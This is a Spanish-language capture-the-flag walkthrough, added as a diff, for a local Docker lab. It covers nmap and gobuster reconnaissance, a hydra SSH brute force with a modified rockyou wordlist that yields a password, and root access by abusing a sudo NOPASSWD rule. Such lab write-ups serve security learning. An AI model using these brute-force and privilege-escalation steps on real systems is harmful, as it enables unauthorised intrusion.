@@ -1,0 +1,40 @@
+1. Reconocimiento:
+
+- NMAP:
+	nmap -sC -sV 172.17.0.2 (-sC Scripts comunes, -sV Descubrir versiones)
+
+- GOBUSTER:
+	
+	descubro directorios gobuster dir -u http://172.17.0.2 -w /usr/share/wordlists/dirb/common.txt -x php,html,js,txt,css
+
+	descubro index.html, y un texto que dice "tails"
+
+2. Explotacion:
+
+- Hydra:
+	
+	Uso la wordlist de rockyou con el usuario
+	hydra -l tails -P /usr/share/wordlists/rockyou.txt ssh://172.17.0.2 
+
+	Como tarda mucho, saco los espacios con el sed (sed 's/^[[:space:]]*//') e invierto el archivo con tac ( tac rockyou1.txt ). Con tac puedo guardar directamente el archivo invertido en un lugar nuevo (por ej. tac test.txt > test1.txt ), tac rockyou1.txt | sed 's/^[[:space:]]*//' > limpioespacio.txt
+
+	
+	hydra -l tails -P limpioespacio.txt ssh://172.17.0.2 
+
+	[22][ssh] host: 172.17.0.2   login: tails   password: 3117548331
+
+
+- Como obtener root:
+
+	- Ingreso con la contra descubierta.
+	
+	- Enumero los permisos sobre los directorios con sudo -l, y me da que el usuario sonic tiene permisos sobre
+	todos
+		User tails may run the following commands on a994b3e7c08b:
+    			(sonic) NOPASSWD: ALL
+
+	- Me logueo en el otro usuario, en el directorio /bin/bash
+		sudo -u sonic /bin/bash -p
+	
+	- Como tengo todos los permisos, me hago root -> sudo su
+
